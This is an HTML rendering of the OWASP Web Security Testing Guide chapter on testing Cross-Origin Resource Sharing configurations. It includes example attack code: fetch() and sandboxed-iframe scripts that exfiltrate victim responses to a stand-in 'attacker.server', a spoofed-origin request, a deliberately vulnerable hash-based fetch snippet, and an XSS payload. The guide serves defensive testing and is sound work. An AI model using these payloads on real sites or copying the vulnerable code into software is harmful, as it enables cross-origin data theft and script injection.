@@ -1,0 +1,180 @@
+<meta charset=utf-8><meta name=viewport content='width=device-width'><meta name=color-scheme content='light dark'><meta http-equiv=Content-Security-Policy content="script-src 'none'"><style>body{font:16px/1.6 system-ui;max-width:52rem;margin:auto;padding:1rem}pre{overflow:auto}table{border-collapse:collapse}td,th{border:1px solid #888;padding:4px}</style><h1 id="cross-origin-resource-sharing">Cross Origin Resource Sharing</h1>
+<table>
+<thead>
+<tr>
+<th>ID</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>WSTG-CLNT-07</td>
+</tr>
+</tbody>
+</table>
+<h2 id="summary">Summary</h2>
+<p><a href="https://en.wikipedia.org/wiki/Cross-origin_resource_sharing">Cross Origin Resource Sharing</a> (CORS) is a mechanism that enables a web browser to perform cross-domain requests using APIs such as <code>fetch()</code> and <code>XMLHttpRequest</code> (XHR) in a controlled manner. In the past, XHR only allowed requests to be sent within the same origin as it was restricted by the <a href="https://developer.mozilla.org/en-US/docs/Web/Security/Defenses/Same-origin_policy">Same Origin Policy</a> (SOP).</p>
+<p>Cross-origin requests have an <a href="https://fetch.spec.whatwg.org/#origin-header"><code>Origin</code></a> header that identifies the origin initiating the request (scheme, host, and port, such as <code>https://example.com:8443</code>, or <code>null</code>) and is always sent to the server. CORS defines the protocol to use between a web browser and a server to determine whether a cross-origin request is allowed. HTTP <a href="https://en.wikipedia.org/wiki/Cross-origin_resource_sharing#Headers">headers</a> are used to accomplish this.</p>
+<p>The <a href="https://fetch.spec.whatwg.org/#http-cors-protocol">WHATWG Fetch Living Standard (CORS Protocol)</a> (superseding the retired W3C CORS specification) mandates that a pre-flight OPTIONS request is sent in advance for requests that are not simple: requests that use a method other than <a href="https://fetch.spec.whatwg.org/#cors-safelisted-method"><code>GET</code>, <code>HEAD</code>, or <code>POST</code></a>, or that set a header outside the <a href="https://fetch.spec.whatwg.org/#cors-safelisted-request-header">CORS-safelisted request headers</a>, such as a <code>Content-Type</code> other than <code>application/x-www-form-urlencoded</code>, <code>multipart/form-data</code>, or <code>text/plain</code>. Sending credentials does not by itself trigger a pre-flight, so a simple <code>GET</code> or <code>POST</code> that carries cookies reaches the server without one. The pre-flight request checks the methods and headers allowed by the server, and if credentials are permitted. Based on the result of the OPTIONS request, the browser decides whether the request is allowed or not.</p>
+<h3 id="origin-access-control-allow-origin">Origin &amp; Access-Control-Allow-Origin</h3>
+<p>The <code>Origin</code> request header is always sent by the browser in a CORS request and indicates the origin of the request. The Origin header cannot be changed from JavaScript as <a href="https://developer.mozilla.org/en-US/docs/Glossary/Forbidden_request_header">the browser (the user-agent) blocks its modification</a>; however, relying on this header for Access Control checks is not a good idea as it may be spoofed outside the browser, for example by using a proxy, so you still need to check that application-level protocols are used to protect sensitive data.</p>
+<p><code>Access-Control-Allow-Origin</code> is a response header used by a server to indicate which origin is allowed to read the response. Its value is a single origin, <code>null</code>, or the <code>*</code> wildcard; it cannot hold a list of origins, which is why servers that allow several origins often echo back the <code>Origin</code> request header. Based on the CORS specification it is up to the client to determine and enforce the restriction of whether the client has access to the response data based on this header.</p>
+<p>From a security testing perspective you should look for insecure configurations as for example using a <code>*</code> wildcard as value of the <code>Access-Control-Allow-Origin</code> header that means all domains are allowed. Another insecure example is when the server returns back the origin header without any additional checks, which can lead to access of sensitive data. This configuration of allowing cross-origin requests is very insecure and is not acceptable in general terms, except in the case of a public API that is intended to be accessible by everyone.</p>
+<h3 id="access-control-request-method-access-control-allow-methods">Access-Control-Request-Method &amp; Access-Control-Allow-Methods</h3>
+<p>The <code>Access-Control-Request-Method</code> header is used when a browser performs a preflight OPTIONS request and lets the client indicate the request method of the final request. On the other hand, the <code>Access-Control-Allow-Methods</code> is a response header used by the server to describe the methods the clients are allowed to use.</p>
+<h3 id="access-control-request-headers-access-control-allow-headers">Access-Control-Request-Headers &amp; Access-Control-Allow-Headers</h3>
+<p>These two headers are used between the browser and the server to determine which headers can be used to perform a cross-origin request.</p>
+<h3 id="access-control-allow-credentials">Access-Control-Allow-Credentials</h3>
+<p>This response header allows browsers to read the response when credentials are passed. When the header is sent, the web application must set an origin to the value of the <code>Access-Control-Allow-Origin</code> header. The <code>Access-Control-Allow-Credentials</code> header cannot be used along with the <code>Access-Control-Allow-Origin</code> header whose value is the <code>*</code> wildcard like the following:</p>
+<pre><code class="language-http">Access-Control-Allow-Origin: *
+Access-Control-Allow-Credentials: true
+</code></pre>
+<h3 id="input-validation">Input Validation</h3>
+<p>CORS allows cross-domain requests to be made with the <code>fetch()</code> and XHR APIs, which can introduce security vulnerabilities that did not exist when requests were limited to the same origin. Interesting points of the code to exploit would be URLs that are passed to <code>fetch()</code> or <code>XMLHttpRequest</code> without validation, specially if absolute URLs are allowed because that could lead to code injection. Likewise, other part of the application that can be exploited is if the response data is not escaped and the tester can control it by providing user-supplied input.</p>
+<h3 id="other-headers">Other Headers</h3>
+<p>There are other headers involved like <code>Access-Control-Max-Age</code> that determines the time a preflight request can be cached in the browser, or <a href="https://fetch.spec.whatwg.org/#http-access-control-expose-headers"><code>Access-Control-Expose-Headers</code></a> that lists the response headers a script may read in addition to the <a href="https://fetch.spec.whatwg.org/#cors-safelisted-response-header-name">CORS-safelisted response headers</a> (<code>Cache-Control</code>, <code>Content-Language</code>, <code>Content-Length</code>, <code>Content-Type</code>, <code>Expires</code>, <code>Last-Modified</code>, and <code>Pragma</code>).</p>
+<p>To review CORS headers, refer to the <a href="https://developer.mozilla.org/en-US/docs/Web/HTTP/Guides/CORS#The_HTTP_response_headers">CORS MDN document</a>.</p>
+<h2 id="test-objectives">Test Objectives</h2>
+<ul>
+<li>Identify endpoints that implement CORS.</li>
+<li>Ensure that the CORS configuration is secure or harmless.</li>
+</ul>
+<h2 id="how-to-test">How to Test</h2>
+<p>A tool such as <a href="https://www.zaproxy.org">ZAP</a> can enable testers to intercept HTTP headers, which can reveal how CORS is used. Testers should pay particular attention to the <code>Access-Control-Allow-Origin</code> and <code>Access-Control-Allow-Credentials</code> response headers to learn which origins are allowed to read the response. Sending the same request with different <code>Origin</code> values, such as an attacker-controlled origin or <code>null</code>, shows whether the server reflects the value it receives. If it does, check that the response also lists <code>Origin</code> in its <code>Vary</code> header (for example, <code>Vary: Origin</code>). Without it, a shared or browser cache can store a response that allows one origin and serve it to requests from another (<a href="https://fetch.spec.whatwg.org/#cors-protocol-and-http-caches">Fetch Standard: CORS protocol and HTTP caches</a>). Also, in some cases, manual inspection of the JavaScript is needed to determine whether the code is vulnerable to code injection due to improper handling of user supplied input.</p>
+<h3 id="cors-misconfiguration">CORS Misconfiguration</h3>
+<p>Setting the wildcard to the <code>Access-Control-Allow-Origin</code> header (that is, <code>Access-Control-Allow-Origin: *</code>) is not secure if the response contains sensitive information. Although it cannot be used with the <code>Access-Control-Allow-Credentials: true</code> at the same time, it can be dangerous where the access control is done solely by the firewall rules or the source IP addresses, other than being protected by credentials.</p>
+<h4 id="wildcard-access-control-allow-origin">Wildcard Access-Control-Allow-Origin</h4>
+<p>A tester can check if the <code>Access-Control-Allow-Origin: *</code> exists in the HTTP response messages.</p>
+<pre><code class="language-http">HTTP/1.1 200 OK
+[...]
+Access-Control-Allow-Origin: *
+Content-Length: 4
+Content-Type: application/xml
+
+[Response Body]
+</code></pre>
+<p>If a response contains sensitive data, an attacker can steal it through the usage of <code>fetch()</code>:</p>
+<pre><code class="language-html">&lt;html&gt;
+    &lt;head&gt;&lt;/head&gt;
+    &lt;body&gt;
+        &lt;script&gt;
+            // victim.site: vulnerable server with `Access-Control-Allow-Origin: *` header
+            fetch(&quot;https://victim.site&quot;)
+                .then(function (response) { return response.text(); })
+                .then(function (text) {
+                    // attacker.server: attacker listener to steal response
+                    fetch(&quot;https://attacker.server&quot;, { method: &quot;POST&quot;, body: text, mode: &quot;no-cors&quot; });
+                });
+        &lt;/script&gt;
+    &lt;/body&gt;
+&lt;/html&gt;
+</code></pre>
+<h4 id="dynamic-cors-policy">Dynamic CORS Policy</h4>
+<p>A modern web application or API may be implemented to allow cross-origin requests dynamically, generally in order to allow the requests from the sub domains like the following:</p>
+<pre><code class="language-php">if (preg_match('|\.example\.com$|', $_SERVER['HTTP_ORIGIN'])) {
+   header(&quot;Access-Control-Allow-Origin: {$_SERVER['HTTP_ORIGIN']}&quot;);
+   ...
+}
+</code></pre>
+<p>In this example, all the requests whose <code>Origin</code> is a subdomain of example.com will be allowed. The check must be made on the <code>Origin</code> request header (<code>$_SERVER['HTTP_ORIGIN']</code>), not on the server's own name such as <code>$_SERVER['SERVER_NAME']</code>, which is the same for every request and so would reflect any origin. It must also be ensured that the regular expression that is used to match is complete. Otherwise, if it was simply matched with <code>example.com</code> (without <code>$</code> appended), attackers might be able to bypass the CORS policy by appending their domain to the <code>Origin</code> header.</p>
+<pre><code class="language-http">GET /test.php HTTP/1.1
+Host: example.com
+[...]
+Origin: https://example.com.attacker.com
+Cookie: &lt;session cookie&gt;
+</code></pre>
+<p>When the request above is sent, if the following response is returned with the <code>Access-Control-Allow-Origin</code> whose value is the same as the attacker's input, the attacker can read the response afterwards and access sensitive information that is only accessible by a victim user.</p>
+<pre><code class="language-http">HTTP/1.1 200 OK
+[...]
+Access-Control-Allow-Origin: https://example.com.attacker.com
+Access-Control-Allow-Credentials: true
+Content-Length: 4
+Content-Type: application/xml
+
+[Response Body]
+</code></pre>
+<h4 id="allowlisted-null-origin-value">Allowlisted Null Origin Value</h4>
+<p>The <code>Origin</code> header may have the value <code>null</code> in specific situations, such as requests triggered from a local file, a redirect, or a serialized object. Developers sometimes allowlist the <code>null</code> origin to facilitate local development or to support non-web clients.</p>
+<p>However, the <code>null</code> origin serves as a "wildcard" that can be exploited. An attacker can programmatically generate a request with the origin <code>null</code> by using a sandboxed <code>iframe</code>.</p>
+<p>If the server simply reflects the <code>null</code> origin in the response headers, especially with credentials allowed, it creates a vulnerability similar to the generic wildcard.</p>
+<pre><code class="language-http">HTTP/1.1 200 OK
+[...]
+Access-Control-Allow-Origin: null
+Access-Control-Allow-Credentials: true
+Content-Length: 4
+Content-Type: application/xml
+</code></pre>
+<p>In an exploit scenario, an attacker embeds a sandboxed <code>iframe</code> on their malicious site. The <code>sandbox</code> attribute forces the browser to set the <code>Origin</code> of requests initiated from within that frame to <code>null</code>.</p>
+<pre><code class="language-html">&lt;iframe sandbox=&quot;allow-scripts allow-top-navigation allow-forms&quot; src=&quot;data:text/html,
+    &lt;script&gt;
+        fetch('https://victim.site/sensitive-data', {
+            method: 'GET',
+            credentials: 'include' // Essential for sending cookies/auth headers
+        })
+        .then(response =&gt; response.text())
+        .then(data =&gt; {
+            // Exfiltrate data to attacker's server
+            location.href = 'https://attacker.server/log?data=' + btoa(data);
+        });
+    &lt;/script&gt;&quot;&gt;
+&lt;/iframe&gt;
+</code></pre>
+<p>Consequently, the browser sees the request coming from <code>null</code>, the server allows <code>null</code>, and the attacker successfully reads the sensitive response.</p>
+<h3 id="input-validation-weakness">Input Validation Weakness</h3>
+<p>The CORS concept can be viewed from a completely different angle. An attacker may allow their CORS policy on purpose to inject code to the target web application.</p>
+<h4 id="remote-xss-with-cors">Remote XSS with CORS</h4>
+<p>This code makes a request to the resource passed after the <code>#</code> character in the URL, initially used to get resources in the same server.</p>
+<p>Vulnerable code:</p>
+<pre><code class="language-html">&lt;script&gt;
+    var resource = location.hash.substring(1);
+    fetch(resource)
+        .then(function (response) {
+            return response.ok ? response.text() : Promise.reject(response.status);
+        })
+        .then(function (text) {
+            document.getElementById(&quot;div1&quot;).innerHTML = text;
+        });
+&lt;/script&gt;
+
+&lt;body&gt;
+    &lt;div id=&quot;div1&quot;&gt;&lt;/div&gt;
+&lt;/body&gt;
+</code></pre>
+<p>For example, a request like this will show the contents of the <code>profile.php</code> file:</p>
+<p><code>https://example.foo/main.php#profile.php</code></p>
+<p>Request and response generated by <code>https://example.foo/profile.php</code>:</p>
+<pre><code class="language-html">GET /profile.php HTTP/1.1
+Host: example.foo
+[...]
+Referer: https://example.foo/main.php
+Connection: keep-alive
+
+HTTP/1.1 200 OK
+[...]
+Content-Length: 25
+Content-Type: text/html
+
+[Response Body]
+</code></pre>
+<p>Now, as there is no URL validation, the tester can inject a remote script, that will be injected and executed in the context of the <code>example.foo</code> domain, with a URL like this:</p>
+<pre><code class="language-text">https://example.foo/main.php#https://attacker.bar/file.php
+</code></pre>
+<p>Request and response generated by <code>https://attacker.bar/file.php</code>:</p>
+<pre><code class="language-html">GET /file.php HTTP/1.1
+Host: attacker.bar
+[...]
+Referer: https://example.foo/main.php
+origin: https://example.foo
+
+HTTP/1.1 200 OK
+[...]
+Access-Control-Allow-Origin: *
+Content-Length: 92
+Content-Type: text/html
+
+Injected Content from attacker.bar &lt;img src=&quot;#&quot; onerror=&quot;alert('Domain: '+document.domain)&quot;&gt;
+</code></pre>
+<h2 id="references">References</h2>
+<ul>
+<li><a href="https://cheatsheetseries.owasp.org/cheatsheets/HTML5_Security_Cheat_Sheet.html#cross-origin-resource-sharing">OWASP HTML5 Security Cheat Sheet</a></li>
+<li><a href="https://developer.mozilla.org/en-US/docs/Web/HTTP/Guides/CORS">MDN Cross-Origin Resources Sharing</a></li>
+</ul><hr><small>From github.com/OWASP/wstg, CC BY-SA 4.0. Converted to HTML; images removed.</small>
